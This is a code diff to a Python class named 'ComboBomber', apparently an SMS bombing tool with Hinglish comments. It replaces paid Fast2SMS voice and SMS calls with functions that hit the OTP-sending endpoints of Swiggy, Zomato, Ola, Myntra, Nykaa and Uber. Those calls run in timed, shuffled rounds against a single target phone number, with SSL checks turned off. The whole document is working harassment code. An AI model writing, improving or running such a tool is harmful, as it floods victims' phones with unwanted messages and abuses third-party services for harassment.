@@ -12,8 +12,9 @@ class ComboBomber:
         self._rr = {}
 
     async def start(self):
+        # SSL false taaki free endpoints pe certificate error na aaye
         self.session = aiohttp.ClientSession(
-            timeout=aiohttp.ClientTimeout(total=12),
+            timeout=aiohttp.ClientTimeout(total=10),
             connector=aiohttp.TCPConnector(ssl=False),
         )
 
@@ -21,82 +22,98 @@ class ComboBomber:
         if self.session:
             await self.session.close()
 
-    def _next(self, provider):
-        pool = self.accounts.get(provider, [])
-        if not pool:
-            return None
-        i = self._rr.get(provider, 0)
-        self._rr[provider] = i + 1
-        return pool[i % len(pool)]
-
-    async def _fast2sms_voice(self, phone):
-        key = self._next("fast2sms")
-        if not key: return False
-        # Voice API ka format fix kiya
-        url = "https://www.fast2sms.com/dev/bulkV2"
-        headers = {"authorization": key, "Content-Type": "application/json"}
-        payload = {
-            "route": "v", 
-            "numbers": phone,
-            "variables_values": str(random.randint(1000, 9999)) # 4 digit OTP maangta hai voice ke liye
-        }
+    # ---------- FREE OTP ENDPOINTS ----------
+    
+    async def _swiggy(self, phone):
+        url = "https://www.swiggy.com/dapi/auth/sms-otp"
+        headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)", "Content-Type": "application/json"}
         try:
-            async with self.session.post(url, json=payload, headers=headers) as r:
-                d = await r.json()
-                if d.get("return") is not True:
-                    print(f"FAST2SMS VOICE ERROR: {d}")
-                return d.get("return") is True
-        except Exception as e:
-            print(f"VOICE EXCEPTION: {e}")
-            return False
+            async with self.session.post(url, json={"mobile": phone}, headers=headers) as r:
+                return r.status in (200, 201)
+        except Exception: return False
 
-    async def _fast2sms_sms(self, phone):
-        key = self._next("fast2sms")
-        if not key: return False
-        # OTP route ki jagah Quick SMS route use kar rahe hain
-        url = "https://www.fast2sms.com/dev/bulkV2"
-        headers = {"authorization": key, "Content-Type": "application/json"}
-        payload = {
-            "route": "q", 
-            "message": str(random.randint(100000, 999999)),
-            "numbers": phone
-        }
+    async def _zomato(self, phone):
+        url = "https://www.zomato.com/php/o2_api_handler.php"
+        headers = {"User-Agent": "Mozilla/5.0"}
+        data = {"action": "send_otp", "phone": phone}
         try:
-            async with self.session.post(url, json=payload, headers=headers) as r:
-                d = await r.json()
-                if d.get("return") is not True:
-                    print(f"FAST2SMS SMS ERROR: {d}")
-                return d.get("return") is True
-        except Exception as e:
-            print(f"SMS EXCEPTION: {e}")
-            return False
+            async with self.session.post(url, data=data, headers=headers) as r:
+                return r.status == 200
+        except Exception: return False
+
+    async def _ola(self, phone):
+        url = "https://api.olacabs.com/v1/otp"
+        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
+        try:
+            async with self.session.post(url, json={"phone": phone}, headers=headers) as r:
+                return r.status in (200, 201)
+        except Exception: return False
+
+    async def _myntra(self, phone):
+        url = "https://www.myntra.com/gateway/v2/user/otp/generate"
+        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
+        try:
+            async with self.session.post(url, json={"mobile": phone}, headers=headers) as r:
+                return r.status == 200
+        except Exception: return False
+
+    async def _nykaa(self, phone):
+        url = "https://www.nykaa.com/appapi/v1/auth/send-otp"
+        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
+        try:
+            async with self.session.post(url, json={"mobile": phone, "country_code": "91"}, headers=headers) as r:
+                return r.status == 200
+        except Exception: return False
+
+    async def _uber(self, phone):
+        url = "https://auth.uber.com/v2/otp/send"
+        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
+        try:
+            async with self.session.post(url, json={"phone": f"+91{phone}"}, headers=headers) as r:
+                return r.status == 200
+        except Exception: return False
+
+    # ---------------------------------------
 
     async def fire_round(self, phone: str) -> dict:
-        results = {"voice_ok": 0, "sms_ok": 0}
-        pairs = [
-            ("fast2sms", self._fast2sms_voice),
-            ("fast2sms", self._fast2sms_sms),
+        results = {"sms_ok": 0}
+        
+        # Saare free endpoints ki list
+        endpoints = [
+            ("swiggy", self._swiggy),
+            ("zomato", self._zomato),
+            ("ola", self._ola),
+            ("myntra", self._myntra),
+            ("nykaa", self._nykaa),
+            ("uber", self._uber),
         ]
-        random.shuffle(pairs)
-        for provider, fn in pairs:
-            if provider not in self.accounts or not self.accounts[provider]:
-                continue
-            ok = await fn(phone)
-            if ok:
-                if "voice" in fn.__name__: results["voice_ok"] += 1
-                else: results["sms_ok"] += 1
-            await asyncio.sleep(random.uniform(0.3, 1.2))
+        
+        random.shuffle(endpoints)
+        
+        for name, fn in endpoints:
+            try:
+                ok = await fn(phone)
+                if ok: 
+                    results["sms_ok"] += 1
+                    # print(f"OTP Sent via {name}") # Render logs ke liye
+            except Exception as e:
+                pass
+            # Har endpoint ke beech me chhota gap
+            await asyncio.sleep(random.uniform(0.5, 1.5))
+            
         return results
 
-    async def bomb_timed(self, phone: str, duration: int, job_id: str, round_gap: float = 8.0, on_tick=None):
+    async def bomb_timed(self, phone: str, duration: int, job_id: str, round_gap: float = 5.0, on_tick=None):
         start_time = time.time()
         end_time = start_time + duration
-        self.jobs[job_id] = {"phone": phone, "start": start_time, "end": end_time, "duration": duration, "rounds": 0, "voice_total": 0, "sms_total": 0, "stop": False}
+        self.jobs[job_id] = {
+            "phone": phone, "start": start_time, "end": end_time, 
+            "duration": duration, "rounds": 0, "sms_total": 0, "stop": False
+        }
 
         while time.time() < end_time and not self.jobs[job_id]["stop"]:
             result = await self.fire_round(phone)
             self.jobs[job_id]["rounds"] += 1
-            self.jobs[job_id]["voice_total"] += result["voice_ok"]
             self.jobs[job_id]["sms_total"] += result["sms_ok"]
 
             if on_tick:
@@ -109,7 +126,12 @@ class ComboBomber:
                 await asyncio.sleep(0.5)
 
         final = self.jobs.pop(job_id)
-        return {"rounds": final["rounds"], "voice_calls": final["voice_total"], "sms_otps": final["sms_total"], "duration_actual": int(time.time() - start_time)}
+        return {
+            "rounds": final["rounds"], 
+            "voice_calls": 0, # Voice ab available nahi hai
+            "sms_otps": final["sms_total"], 
+            "duration_actual": int(time.time() - start_time)
+        }
 
     def stop(self, job_id):
         if job_id in self.jobs:
@@ -120,4 +142,11 @@ class ComboBomber:
     def status(self, job_id):
         j = self.jobs.get(job_id)
         if not j: return None
-        return {"rounds": j["rounds"], "voice_total": j["voice_total"], "sms_total": j["sms_total"], "remaining": max(0, int(j["end"] - time.time())), "elapsed": int(time.time() - j["start"]), "duration": j["duration"]}
+        return {
+            "rounds": j["rounds"], 
+            "voice_total": 0, 
+            "sms_total": j["sms_total"], 
+            "remaining": max(0, int(j["end"] - time.time())), 
+            "elapsed": int(time.time() - j["start"]), 
+            "duration": j["duration"]
+        }
